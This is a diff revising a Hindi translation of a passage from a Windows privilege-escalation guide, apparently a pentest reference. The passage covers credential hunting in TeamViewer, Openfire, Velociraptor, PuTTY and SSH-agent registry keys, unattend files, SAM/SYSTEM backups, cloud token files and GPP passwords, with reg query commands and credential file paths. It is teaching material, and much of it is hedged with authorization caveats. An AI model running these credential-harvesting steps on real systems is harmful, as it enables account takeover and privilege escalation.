-कुछ पुराने remote-support इंस्टॉलेशन, तय application registry keys के अंतर्गत password से जुड़े value names रखते हैं। उदाहरण के लिए, [vendor की registry-key व्याख्या](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988) के अनुसार, TeamViewer का `SecurityPasswordAES`, version 9 से पहले configured static session password की पहचान करता था। Value-name marker केवल जाँच के लिए एक संकेत है: उस credential का आकलन करने से पहले installed version, पढ़े जा सकने वाले value data, format और मौजूदा authentication behavior की पुष्टि करें। Remote-support password से अधिक privileged Windows account तक पहुँचने के लिए यह भी ज़रूरी है कि वही password वास्तव में उस account के लिए दोबारा इस्तेमाल हुआ हो और उस account का उपयोग करने की अनुमति हो। सामान्य enumeration output में ciphertext और recovered passwords न दिखाएँ।
+कुछ पुराने रिमोट-सपोर्ट इंस्टॉलेशन में निश्चित ऐप्लिकेशन रजिस्ट्री कुंजियों के अंतर्गत पासवर्ड-संबंधी मान-नाम मौजूद रहते हैं। उदाहरण के लिए, विक्रेता की [रजिस्ट्री-कुंजी संबंधी व्याख्या](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988) के अनुसार, TeamViewer का `SecurityPasswordAES` संस्करण 9 से पहले कॉन्फ़िगर किए गए स्थिर सत्र पासवर्ड की पहचान करता था। मान-नाम का संकेत केवल समीक्षा का सुराग है: उस क्रेडेंशियल का आकलन करने से पहले इंस्टॉल किए गए संस्करण, पढ़े जा सकने वाले मान-डेटा, फ़ॉर्मैट और मौजूदा प्रमाणीकरण व्यवहार की पुष्टि करें। रिमोट-सपोर्ट पासवर्ड से अधिक विशेषाधिकार वाले Windows खाते तक पहुँचने के लिए, उस खाते के लिए पासवर्ड का वास्तविक पुनः उपयोग और प्राधिकरण भी आवश्यक है। नियमित गणना के आउटपुट में सिफरटेक्स्ट और पुनर्प्राप्त पासवर्ड शामिल न करें।
 
-### Protected sheets वाली साझा spreadsheets
+### <span class="translation-source-anchor" id="shared-spreadsheets-with-protected-sheets"></span>सुरक्षित शीट वाली साझा स्प्रेडशीट
 
-यदि संदेह हो कि पढ़ी जा सकने वाली साझा workbook में account data है, तो **file encryption** और worksheet protection या hidden columns में अंतर करें। [Microsoft के अनुसार](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel), worksheet protection editing को नियंत्रित करता है और security feature नहीं है; इससे अपने-आप यह साबित नहीं होता कि workbook की सामग्री encrypted है। केवल अधिकृत और प्रासंगिक files की जाँच करें, और व्यापक enumeration के दौरान संभावित secrets न दिखाएँ। केवल पढ़ा जा सकने वाला `.xlsx` path, protected sheet या hidden column यह साबित नहीं करता कि credentials मौजूद हैं या किसी account के पास अधिक privileges हैं; वास्तविक data और मौजूदा account rights की अलग से पुष्टि करें।
+यदि संदेह हो कि पढ़ी जा सकने वाली साझा वर्कबुक में खाते का डेटा है, तो **फ़ाइल एन्क्रिप्शन** को वर्कशीट सुरक्षा या छिपे हुए कॉलम से अलग समझें। [Microsoft बताता है](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel) कि वर्कशीट सुरक्षा संपादन को नियंत्रित करती है और यह सुरक्षा सुविधा नहीं है; इससे अपने-आप यह साबित नहीं होता कि वर्कबुक की सामग्री एन्क्रिप्ट की गई है। केवल अधिकृत और प्रासंगिक फ़ाइलों की समीक्षा करें और व्यापक गणना के दौरान संभावित गोपनीय जानकारी को प्रिंट करने से बचें। केवल पढ़ा जा सकने वाला `.xlsx` पथ, सुरक्षित शीट या छिपा हुआ कॉलम यह साबित नहीं करता कि क्रेडेंशियल मौजूद हैं या किसी खाते के पास अधिक विशेषाधिकार हैं; वास्तविक डेटा और मौजूदा खाते के अधिकारों की अलग-अलग पुष्टि करें।
 
-### CI server में रखे गए change patches
+### <span class="translation-source-anchor" id="ci-server-retained-change-patches"></span>CI सर्वर में सुरक्षित रखे गए बदलाव-पैच
 
-CI server, build पूरा होने के बाद भी अपने data directory में जमा किए गए source changes रख सकता है। [TeamCity के दस्तावेज़](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) में `system/changes` को remote-run changes के storage के रूप में बताया गया है; data directory को configure किया जा सकता है और यह ज़रूरी नहीं कि `ProgramData` के अंतर्गत हो। पढ़ा जा सकने वाला patch, credential file, encryption key या दोनों का उपयोग करने वाली script के हटाए गए या जोड़े गए references को सुरक्षित रख सकता है। उदाहरण के लिए, PowerShell का `ConvertTo-SecureString -Key` workflow, AES key और encrypted string—दोनों मांगता है; [Microsoft के दस्तावेज़](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) के अनुसार, key अलग से दी जाती है। पहले केवल उपलब्ध patch names की जाँच करें; फिर, अनुमति होने पर, संबंधित सामग्री देखें और सामान्य enumeration output में secrets न दिखाएँ। केवल patch path, encrypted value या key reference से valid credential या higher-privilege access साबित नहीं होता। Data-directory ACLs को सीमित रखें और build changes में secrets commit न करें।
+बिल्ड पूरा होने के बाद भी CI सर्वर अपनी डेटा डायरेक्टरी में सबमिट किए गए सोर्स बदलाव रख सकता है। [TeamCity के दस्तावेज़](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) में `system/changes` को रिमोट-रन बदलावों के संग्रहण स्थान के रूप में बताया गया है; डेटा डायरेक्टरी कॉन्फ़िगर की जा सकती है और ज़रूरी नहीं कि वह `ProgramData` के अंतर्गत हो। पठनीय पैच किसी क्रेडेंशियल फ़ाइल, एन्क्रिप्शन कुंजी या दोनों का उपयोग करने वाली स्क्रिप्ट के हटाए गए या जोड़े गए संदर्भों को सुरक्षित रख सकता है। उदाहरण के लिए, PowerShell का `ConvertTo-SecureString -Key` वर्कफ़्लो AES कुंजी और एन्क्रिप्ट की गई स्ट्रिंग—दोनों की माँग करता है; [Microsoft के दस्तावेज़ बताते हैं](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) कि कुंजी अलग से दी जाती है। पहले केवल सुलभ पैच नामों की समीक्षा करें, फिर नियमित गणना आउटपुट में रहस्य प्रिंट किए बिना, प्राधिकरण के तहत प्रासंगिक सामग्री का निरीक्षण करें। केवल पैच पथ, एन्क्रिप्ट किया गया मान या कुंजी का संदर्भ किसी वैध क्रेडेंशियल या उच्च विशेषाधिकार वाली पहुँच को साबित नहीं करता। डेटा-डायरेक्टरी के ACL सीमित रखें और बिल्ड में बदलाव करते समय रहस्यों को कमिट करने से बचें।
 
-### Custom local administrator password rotation
+### <span class="translation-source-anchor" id="custom-local-administrator-password-rotation"></span>कस्टम स्थानीय एडमिनिस्ट्रेटर पासवर्ड का रोटेशन
 
-घर में बनाया गया password rotator, encrypted local administrator password को local service में रख सकता है, जबकि datastore credentials किसी पढ़ी जा सकने वाली `.env` file में या updater binary के पास रखे हों। Updater का scheduled task, account, configuration ACLs, listener और datastore permissions—सभी की एक साथ जाँच करें। केवल loopback तक सीमित datastore भी उस local user के लिए पहुँच योग्य है जिसके पास valid credentials हैं, लेकिन authentication मात्र से यह साबित नहीं होता कि उसे संबंधित records पढ़ने की अनुमति है। यदि encryption seed या key material ciphertext के पास उपलब्ध है, तो encryption पर भरोसा करने से पहले key derivation की ठीक से जाँच करें। Exposed seed से Go के [`math/rand`](https://pkg.go.dev/math/rand) का उपयोग करके deterministically AES key निकालने वाली scheme उस password की सुरक्षा के लिए अनुपयुक्त है; Go के दस्तावेज़ इस package को security-sensitive randomness के लिए अनुपयुक्त बताते हैं। किसी recovered password को escalation path मानने से पहले पुष्टि करें कि वह अभी भी valid है और local Administrators-group account का है। केवल scheduled task, `.env` path या encrypted blob से इनमें से कोई भी शर्त साबित नहीं होती। सामान्य enumeration output में passwords और key material न दिखाएँ।
+स्वनिर्मित पासवर्ड रोटेटर किसी स्थानीय सेवा में एन्क्रिप्ट किया हुआ स्थानीय एडमिनिस्ट्रेटर पासवर्ड रख सकता है, जबकि उसके डेटास्टोर क्रेडेंशियल किसी पठनीय `.env` फ़ाइल में या अपडेटर बाइनरी के पास रखे जाते हैं। अपडेटर के शेड्यूल्ड टास्क, खाते, कॉन्फ़िगरेशन ACL, लिसनर और डेटास्टोर अनुमतियों की एक साथ समीक्षा करें। केवल लूपबैक पर उपलब्ध डेटास्टोर तक भी वैध क्रेडेंशियल रखने वाला स्थानीय उपयोगकर्ता पहुँच सकता है, लेकिन केवल प्रमाणीकरण से यह साबित नहीं होता कि उसे संबंधित रिकॉर्ड पढ़ने की अनुमति है। यदि एन्क्रिप्शन सीड या कुंजी सामग्री सिफ़रटेक्स्ट के पास सुलभ है, तो एन्क्रिप्शन पर भरोसा करने से पहले सटीक कुंजी व्युत्पत्ति की समीक्षा करें। Go के [`math/rand`](https://pkg.go.dev/math/rand) का उपयोग करके उजागर सीड से नियतात्मक ढंग से AES कुंजी बनाने वाली योजना उस पासवर्ड की सुरक्षा के लिए अनुपयुक्त है; Go दस्तावेज़ बताते हैं कि यह पैकेज सुरक्षा-संवेदनशील यादृच्छिकता के लिए उपयुक्त नहीं है। किसी बरामद पासवर्ड को विशेषाधिकार-वृद्धि का मार्ग मानने से पहले पुष्टि करें कि वह वर्तमान है और स्थानीय Administrators समूह के खाते का है। केवल शेड्यूल्ड टास्क, `.env` पथ या एन्क्रिप्टेड ब्लॉब इनमें से किसी भी शर्त को साबित नहीं करता। नियमित गणना आउटपुट में पासवर्ड और कुंजी सामग्री शामिल न करें।
 
-Managed local administrator passwords के लिए [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview) का उपयोग करें। इसका directory या Entra-backed storage और access controls, custom local datastore से अलग हैं; इसी तरह, [Elasticsearch roles](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) तय करते हैं कि authenticated datastore user किसी विशेष index को पढ़ सकता है या नहीं।
+प्रबंधित स्थानीय एडमिनिस्ट्रेटर पासवर्ड के लिए [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview) का उपयोग करें। इसकी डायरेक्टरी या Entra-समर्थित स्टोरेज और पहुँच नियंत्रण, कस्टम स्थानीय डेटास्टोर से अलग होते हैं; [Elasticsearch भूमिकाएँ](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) भी तय करती हैं कि प्रमाणीकृत डेटास्टोर उपयोगकर्ता किसी विशिष्ट इंडेक्स को पढ़ सकता है या नहीं।
 
-### Java server plugin archives और credential reuse
+### <span class="translation-source-anchor" id="java-server-plugin-archives-and-credential-reuse"></span>Java सर्वर प्लगइन आर्काइव और क्रेडेंशियल का पुनः उपयोग
 
-कुछ Java server plugins, server की `plugins` directory में JAR archives के रूप में वितरित किए जाते हैं। पढ़े जा सकने वाले custom plugin में embedded service credential वाली configuration या bytecode हो सकती है। Archive की जाँच केवल अनुमति होने पर करें और recovered secrets को सामान्य enumeration output में न दिखाएँ। केवल plugin path से यह साबित नहीं होता कि कोई secret मौजूद है; और recovered service password से higher privileges तभी मिल सकते हैं, जब वह अधिक privileged account के लिए भी valid हो। संबंधित file ACLs जाँचें और दोबारा इस्तेमाल किए गए credentials को अलग-अलग secrets से बदलें। Directory layout के लिए [PaperMC की plugin installation guide](https://docs.papermc.io/paper/adding-plugins/) और archive contents के लिए [Oracle का JAR documentation](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html) देखें।
+कुछ Java सर्वर प्लगइन, सर्वर की `plugins` डायरेक्टरी में JAR आर्काइव के रूप में वितरित किए जाते हैं। पठनीय कस्टम प्लगइन में एम्बेड किया हुआ सेवा क्रेडेंशियल रखने वाला कॉन्फ़िगरेशन या बाइटकोड हो सकता है। आर्काइव की समीक्षा केवल प्राधिकरण मिलने पर करें और बरामद रहस्यों को नियमित गणना आउटपुट से बाहर रखें। केवल प्लगइन पथ से यह साबित नहीं होता कि कोई रहस्य मौजूद है, और बरामद सेवा पासवर्ड से उच्च विशेषाधिकार तभी मिलते हैं जब वह अधिक विशेषाधिकार वाले खाते के लिए भी मान्य हो। संबंधित फ़ाइल ACL जाँचें और पुनः उपयोग किए गए क्रेडेंशियल को अलग-अलग रहस्यों से बदलें। निर्देशिका संरचना के लिए [PaperMC की प्लगइन इंस्टॉलेशन गाइड](https://docs.papermc.io/paper/adding-plugins/) और आर्काइव की सामग्री के लिए [Oracle का JAR दस्तावेज़](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html) देखें।
 
-### Openfire embedded database credentials
+### <span class="translation-source-anchor" id="openfire-embedded-database-credentials"></span>Openfire एम्बेडेड डेटाबेस के क्रेडेंशियल
 
-Embedded database का उपयोग करने वाला Openfire इंस्टॉलेशन, `openfire.script` को `Openfire\embedded-db` के अंतर्गत रख सकता है। यदि मौजूदा account इसे पढ़ सकता है, तो `OFUSER` records और `passwordKey` property—दोनों की जाँच करें। Openfire के [user-provider documentation](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) के अनुसार, passwords plain text में या उस property में रखी key से encrypted करके संग्रहीत किए जा सकते हैं। Recovered password से escalation तभी संभव है, जब वह अब भी किसी अधिक privileged identity के लिए valid हो; केवल file name से न तो read access साबित होता है, न credential reuse। यह path केवल inventory का संकेत है, इसलिए database content और credentials को सामान्य enumeration output में न दिखाएँ।
+एम्बेडेड डेटाबेस का उपयोग करने वाला Openfire इंस्टॉलेशन `openfire.script` को `Openfire\embedded-db` के अंतर्गत रख सकता है। यदि मौजूदा खाते को इसे पढ़ने की अनुमति है, तो `OFUSER` रिकॉर्ड और `passwordKey` प्रॉपर्टी—दोनों की जाँच करें। Openfire का [उपयोगकर्ता-प्रदाता दस्तावेज़](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) बताता है कि पासवर्ड सादे टेक्स्ट में संग्रहीत किए जा सकते हैं या उस प्रॉपर्टी में रखी कुंजी से एन्क्रिप्ट किए जा सकते हैं। पुनर्प्राप्त पासवर्ड विशेषाधिकार-वृद्धि के लिए तभी मायने रखता है, जब वह अब भी अधिक विशेषाधिकार वाली पहचान के लिए मान्य हो; केवल फ़ाइल का नाम न तो पढ़ने की अनुमति सिद्ध करता है, न ही क्रेडेंशियल के दोबारा उपयोग को। पथ केवल इन्वेंटरी का संकेत है, इसलिए नियमित गणना के आउटपुट में डेटाबेस की सामग्री और क्रेडेंशियल शामिल न करें।
 
-अलग `Openfire\conf\openfire.xml` file, बाहरी database इस्तेमाल होने पर भी, admin console के configured ports और bind interface का पता दे सकती है। Openfire अक्सर अपने admin console को loopback पर bind करता है; listener चल रहा हो तो local account फिर भी उस address तक पहुँच सकता है। वास्तविक listener, authorized admin role, plugin-upload policy और Openfire service identity—सभी की जाँच करें। Plugin install कर सकने वाला admin, plugin code को service के context में चला सकता है; यदि service LocalSystem के रूप में चलती है, तो यह context बहुत privileged हो सकता है। Matching account password या पढ़ा जा सकने वाला configuration path मात्र से admin-console access या code execution साबित नहीं होता। Vendor की [installation and plugin-management guide](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) और [plugin-upload API property](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html) देखें।
+अलग `Openfire\conf\openfire.xml` फ़ाइल, बाहरी डेटाबेस के उपयोग के बावजूद, एडमिन कंसोल के कॉन्फ़िगर किए गए पोर्ट और बाइंड इंटरफ़ेस का पता दे सकती है। Openfire आम तौर पर अपने एडमिन कंसोल को लूपबैक पर बाइंड करता है; यदि लिसनर चल रहा हो, तो स्थानीय खाता फिर भी उस पते तक पहुँच सकता है। वास्तविक लिसनर, अधिकृत एडमिन भूमिका, प्लगइन अपलोड नीति और Openfire सेवा की पहचान—इन सभी की एक साथ जाँच करें। प्लगइन इंस्टॉल कर सकने वाला एडमिन प्लगइन कोड को सेवा के संदर्भ में चलवा सकता है; यदि सेवा LocalSystem के रूप में चलती है, तो उसे उच्च विशेषाधिकार प्राप्त हो सकते हैं। मिलता-जुलता खाता पासवर्ड या केवल पढ़ा जा सकने वाला कॉन्फ़िगरेशन पथ, एडमिन कंसोल तक पहुँच या कोड निष्पादन सिद्ध नहीं करता। विक्रेता की [इंस्टॉलेशन और प्लगइन प्रबंधन गाइड](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) देखें और [प्लगइन-अपलोड API प्रॉपर्टी](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html) देखें।
 
-### Forensic management server configuration
+### <span class="translation-source-anchor" id="forensic-management-server-configuration"></span>फॉरेंसिक प्रबंधन सर्वर कॉन्फ़िगरेशन
 
-Velociraptor server configurations, जिनका सामान्य नाम `server.config.yaml` होता है, उनमें internal CA का `CA.private_key` हो सकता है। यदि कम privileges वाला user उस key को पढ़ सकता है, तो वह API client certificate जारी कर सकता है। इससे higher privileges मिलेंगे या नहीं, यह server के user roles, API की पहुँच और server या target agent जिस identity के अंतर्गत execute होता है, उस पर निर्भर करता है। Client configuration में अलग material होता है; उसे ढूँढ़ लेने से server CA तक access साबित नहीं होता। कुछ deployments में CA private key offline रखी जाती है, इसलिए पढ़ी जा सकने वाली server configuration में signing key न भी हो सकती है।
+Velociraptor सर्वर कॉन्फ़िगरेशन, जिनका नाम आम तौर पर `server.config.yaml` होता है, उनमें आंतरिक CA की `CA.private_key` हो सकती है। यदि कम विशेषाधिकार वाला उपयोगकर्ता उस कुंजी को पढ़ सकता है, तो वह API क्लाइंट प्रमाणपत्र बना सकता है। इससे अधिक विशेषाधिकार मिलेंगे या नहीं, यह सर्वर की उपयोगकर्ता भूमिकाओं, API तक पहुँच और सर्वर या लक्षित एजेंट जिस पहचान के अंतर्गत चलता है, उस पर निर्भर करता है। क्लाइंट कॉन्फ़िगरेशन में अलग सामग्री होती है; केवल उसे पा लेने से सर्वर CA तक पहुँच सिद्ध नहीं होती। कुछ डिप्लॉयमेंट CA की निजी कुंजी ऑफ़लाइन रखते हैं, इसलिए पढ़े जा सकने वाले सर्वर कॉन्फ़िगरेशन में हस्ताक्षर करने वाली कुंजी मौजूद न भी हो सकती है।
 
-Windows server पर, उसके installation directory में मौजूद **server** configuration और उसकी protected backup copies के ACL की जाँच करें। एक संभावित location `%ProgramFiles%\VelociraptorServer\server.config.yaml` है; यदि service में कोई दूसरा path configured हो, तो उसी का उपयोग करें। पुष्टि करें कि मौजूदा identity file पढ़ सकती है और `CA.private_key` वास्तव में मौजूद है। Private key को logs या enumeration output में न दिखाएँ। Vendor का `config api_client` workflow client certificate जारी करने के लिए CA key का उपयोग करता है, लेकिन इसके लिए server-side प्रभावी role भी चाहिए; ऐसा role बनाना या बदलना datastore write access या restart मांग सकता है। यदि वे writes उपलब्ध न हों, तो पहले से मौजूद privileged server identity रास्ता दे सकती है। Execution rights वाली API queries संबंधित server या agent context में चलती हैं, जो बहुत privileged हो सकता है।
+Windows सर्वर पर, इंस्टॉलेशन निर्देशिका में **server** कॉन्फ़िगरेशन और किसी भी सुरक्षित बैकअप प्रति की ACL जाँचें। एक संभावित स्थान `%ProgramFiles%\VelociraptorServer\server.config.yaml` है; यदि सेवा का कॉन्फ़िगर किया गया पथ अलग हो, तो उसी का उपयोग करें। पुष्टि करें कि मौजूदा पहचान फ़ाइल पढ़ सकती है और `CA.private_key` वास्तव में मौजूद है। लॉग या गणना के आउटपुट में निजी कुंजी छापने से बचें। विक्रेता का `config api_client` वर्कफ़्लो क्लाइंट प्रमाणपत्र जारी करने के लिए CA कुंजी का उपयोग करता है, लेकिन सर्वर-साइड की प्रभावी भूमिका भी आवश्यक है; इसे बनाना या बदलना डेटास्टोर में लिखने की अनुमति या रीस्टार्ट की मांग कर सकता है। मौजूदा विशेषाधिकार-प्राप्त सर्वर पहचान, ऐसे लेखन उपलब्ध न होने पर भी, एक रास्ता दे सकती है। निष्पादन अधिकारों वाले API क्वेरी संबंधित सर्वर या एजेंट के संदर्भ में चलती हैं, जिन्हें अत्यधिक विशेषाधिकार प्राप्त हो सकते हैं।
 
-Server configuration और backups को restrictive ACLs से सुरक्षित रखें, जहाँ संभव हो CA signing key को offline रखें, और API roles तथा listener access सीमित करें। [Velociraptor API documentation](https://docs.velociraptor.app/docs/server_automation/server_api/) और [security configuration guidance](https://docs.velociraptor.app/docs/deployment/security/) देखें।
+सर्वर कॉन्फ़िगरेशन और बैकअप को कड़े ACL से सुरक्षित रखें, जहाँ संभव हो CA साइनिंग कुंजी को ऑफ़लाइन रखें, और API भूमिकाओं तथा लिसनर तक पहुँच सीमित करें। [Velociraptor API दस्तावेज़](https://docs.velociraptor.app/docs/server_automation/server_api/) और [सुरक्षा कॉन्फ़िगरेशन मार्गदर्शन](https://docs.velociraptor.app/docs/deployment/security/) देखें।
 
-### Putty Creds
+### <span class="translation-source-anchor" id="putty-creds"></span>Putty क्रेडेंशियल
 
 ```bash
 reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s | findstr "HKEY_CURRENT_USER HostName PortNumber UserName PublicKeyFile PortForwardings ConnectionSharing ProxyPassword ProxyUsername" #Check the values saved in each session, user/password could be there
 ```
 
-Solar-PuTTY एक अलग सत्र प्रबंधक है। इसका मूल एन्क्रिप्टेड स्टोर `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat` पर हो सकता है, जबकि निर्यात किए गए सत्र बैकअप का नाम `sessions-backup.dat` हो सकता है और वह कहीं और संग्रहीत हो सकता है। [SolarWinds की निर्यात गाइड](https://thwack.solarwinds.com/discussion/comment/115591) के अनुसार, निर्यात पासवर्ड से एन्क्रिप्ट किए जाते हैं और उनमें सत्र, keys, scripts, tags और संबंध शामिल हो सकते हैं; इसका [support forum](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) मूल स्टोर की पहचान करता है। पहले फ़ाइल अनुमतियाँ और paths जाँचें। इनमें से कोई भी फ़ाइल मिलने से उसका पासवर्ड पता नहीं चलता, न ही यह साबित होता है कि उसमें सहेजे गए credentials अब भी मान्य हैं या उनके पास उच्चतर privileges हैं।
+Solar-PuTTY एक अलग सेशन मैनेजर है। इसका मूल एन्क्रिप्टेड स्टोर `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat` पर हो सकता है, जबकि निर्यात किए गए सेशन बैकअप का नाम `sessions-backup.dat` हो सकता है और इसे कहीं और रखा जा सकता है। [SolarWinds की निर्यात मार्गदर्शिका](https://thwack.solarwinds.com/discussion/comment/115591) के अनुसार निर्यात पासवर्ड से एन्क्रिप्ट किए जाते हैं और उनमें सेशन, कुंजियाँ, स्क्रिप्ट, टैग तथा संबंध शामिल हो सकते हैं; इसका [सहायता फ़ोरम](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) मूल स्टोर की पहचान करता है। पहले फ़ाइल अनुमतियाँ और पथ जाँचें। इनमें से कोई फ़ाइल मिल जाने से उसका पासवर्ड पता नहीं चलता, न ही यह साबित होता है कि उसमें सहेजा गया कोई क्रेडेंशियल अब भी मान्य है या उसे उच्चतर विशेषाधिकार प्राप्त हैं।
 
-### PuTTY SSH होस्ट कुंजियाँ
+### <span class="translation-source-anchor" id="putty-ssh-host-keys"></span>Putty SSH होस्ट कुंजियाँ
 
 ```
 reg query HKCU\Software\SimonTatham\PuTTY\SshHostKeys\
 ```
 
-### Registry में SSH keys
+### <span class="translation-source-anchor" id="ssh-keys-in-registry"></span>रजिस्ट्री में SSH कुंजियाँ
 
-SSH private keys को registry key `HKCU\Software\OpenSSH\Agent\Keys` में store किया जा सकता है, इसलिए देखें कि उसमें कुछ दिलचस्प है या नहीं:
+SSH निजी कुंजियाँ `HKCU\Software\OpenSSH\Agent\Keys` रजिस्ट्री कुंजी के भीतर रखी जा सकती हैं, इसलिए जाँचें कि उसमें कुछ दिलचस्प है या नहीं:
 
 ```bash
 reg query 'HKEY_CURRENT_USER\Software\OpenSSH\Agent\Keys'
 ```
 
-अगर आपको उस path के अंदर कोई entry मिले, तो संभवतः वह एक saved SSH key होगी। यह encrypted रूप में stored होती है, लेकिन इसे [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract) का उपयोग करके आसानी से decrypt किया जा सकता है।\
-इस technique के बारे में अधिक जानकारी यहाँ है: [https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)<sup>[[37]](#references)</sup>
+यदि आपको उस पथ में कोई प्रविष्टि मिलती है, तो संभवतः वह सहेजी गई SSH कुंजी होगी। इसे एन्क्रिप्ट करके रखा जाता है, लेकिन [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract) का उपयोग करके आसानी से डिक्रिप्ट किया जा सकता है।\
+इस तकनीक के बारे में अधिक जानकारी यहाँ है: [https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)<sup>[[37]](#references)</sup>
 
-अगर `ssh-agent` service नहीं चल रही है और आप चाहते हैं कि वह boot पर अपने आप शुरू हो, तो चलाएँ:
+यदि `ssh-agent` सेवा नहीं चल रही है और आप चाहते हैं कि वह बूट पर अपने आप शुरू हो, तो चलाएँ:
 
 ```bash
 Get-Service ssh-agent | Set-Service -StartupType Automatic -PassThru | Start-Service
 ```
 
 > [!TIP]
-> ऐसा लगता है कि यह तकनीक अब मान्य नहीं है। मैंने कुछ ssh keys बनाने, उन्हें `ssh-add` से जोड़ने और ssh के ज़रिए किसी मशीन में लॉगिन करने की कोशिश की। रजिस्ट्री HKCU\Software\OpenSSH\Agent\Keys मौजूद नहीं है और procmon ने असममित key authentication के दौरान `dpapi.dll` का उपयोग नहीं पहचाना।
+> ऐसा लगता है कि यह तकनीक अब मान्य नहीं है। मैंने कुछ SSH कुंजियाँ बनाई, उन्हें `ssh-add` से जोड़ा और SSH के ज़रिए एक मशीन में लॉगिन किया। रजिस्ट्री HKCU\Software\OpenSSH\Agent\Keys मौजूद नहीं है और procmon ने असममित कुंजी प्रमाणीकरण के दौरान `dpapi.dll` के उपयोग की पहचान नहीं की।
 
-### अनअटेंडेड फ़ाइलें
+### <span class="translation-source-anchor" id="unattended-files"></span>अनअटेंडेड फ़ाइलें
 
 ```
 C:\Windows\sysprep\sysprep.xml
@@ -1737,7 +1740,7 @@ dir /s *sysprep.inf *sysprep.xml *unattended.xml *unattend.xml *unattend.txt 2>n
     </UserAccounts>
 ```
 
-### SAM & SYSTEM बैकअप
+### <span class="translation-source-anchor" id="sam--system-backups"></span>SAM और SYSTEM बैकअप
 
 ```bash
 # Usually %SYSTEMROOT% = C:\Windows
@@ -1749,9 +1752,9 @@ dir /s *sysprep.inf *sysprep.xml *unattended.xml *unattend.xml *unattend.txt 2>n
 %SYSTEMROOT%\System32\config\RegBack\system
 ```
 
-Readable Windows Imaging (`.wim`) backup फ़ाइलों में offline `SAM`, `SECURITY`, और `SYSTEM` hives भी हो सकते हैं। स्थानीय रूप से उपलब्ध backup या image directories को प्राथमिकता दें और कुछ भी extract करने से पहले image के **member names** की जाँच करें; केवल `.wim` फ़ाइलनाम से यह साबित नहीं होता कि hives उपलब्ध हैं, और सामान्य `install.wim`, `boot.wim`, तथा recovery images अक्सर गलत सुराग होते हैं। SMB share एक अलग access path है और उसकी जाँच केवल तभी करें जब वह share दायरे में हो। Microsoft की [Windows image guidance](https://learn.microsoft.com/en-us/windows-hardware/manufacture/desktop/work-with-windows-images) और [registry hive file reference](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-hives) देखें।
+पढ़ी जा सकने वाली Windows Imaging (`.wim`) बैकअप फ़ाइलों में ऑफ़लाइन `SAM`, `SECURITY` और `SYSTEM` हाइव भी हो सकते हैं। पहले स्थानीय रूप से उपलब्ध बैकअप या इमेज डायरेक्टरी देखें और कुछ भी निकालने से पहले इमेज के **सदस्य नाम** जाँचें; केवल `.wim` फ़ाइलनाम से यह साबित नहीं होता कि हाइव उजागर हैं, और सामान्य `install.wim`, `boot.wim` तथा रिकवरी इमेज अक्सर भटकाने वाले संकेत होते हैं। SMB शेयर एक अलग पहुँच मार्ग है और इसकी जाँच केवल तभी की जानी चाहिए जब वह शेयर दायरे में हो। Microsoft की [Windows इमेज संबंधी मार्गदर्शिका](https://learn.microsoft.com/en-us/windows-hardware/manufacture/desktop/work-with-windows-images) और [रजिस्ट्री हाइव फ़ाइल संदर्भ](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-hives) देखें।
 
-### क्लाउड क्रेडेंशियल्स
+### <span class="translation-source-anchor" id="cloud-credentials"></span>क्लाउड क्रेडेंशियल
 
 ```bash
 #From user home
@@ -1767,13 +1770,13 @@ AppData\Roaming\gcloud\access_tokens.db
 
 **SiteList.xml** नाम की फ़ाइल खोजें
 
-### Cached GPP Password
+### <span class="translation-source-anchor" id="cached-gpp-password"></span>कैश किया गया GPP पासवर्ड
 
-पहले एक ऐसी सुविधा उपलब्ध थी, जो Group Policy Preferences (GPP) के ज़रिए मशीनों के समूह पर custom local administrator accounts तैनात करने की अनुमति देती थी। हालांकि, इस तरीके में गंभीर सुरक्षा खामियां थीं। पहली, SYSVOL में XML फ़ाइलों के रूप में संग्रहीत Group Policy Objects (GPOs) तक कोई भी domain user पहुंच सकता था। दूसरी, इन GPPs में मौजूद पासवर्ड AES256 से एन्क्रिप्ट किए गए थे, लेकिन इनका default key सार्वजनिक रूप से दस्तावेज़ीकृत था, इसलिए कोई भी authenticated user इन्हें decrypt कर सकता था। इससे गंभीर जोखिम पैदा होता था, क्योंकि उपयोगकर्ताओं को elevated privileges मिल सकते थे।
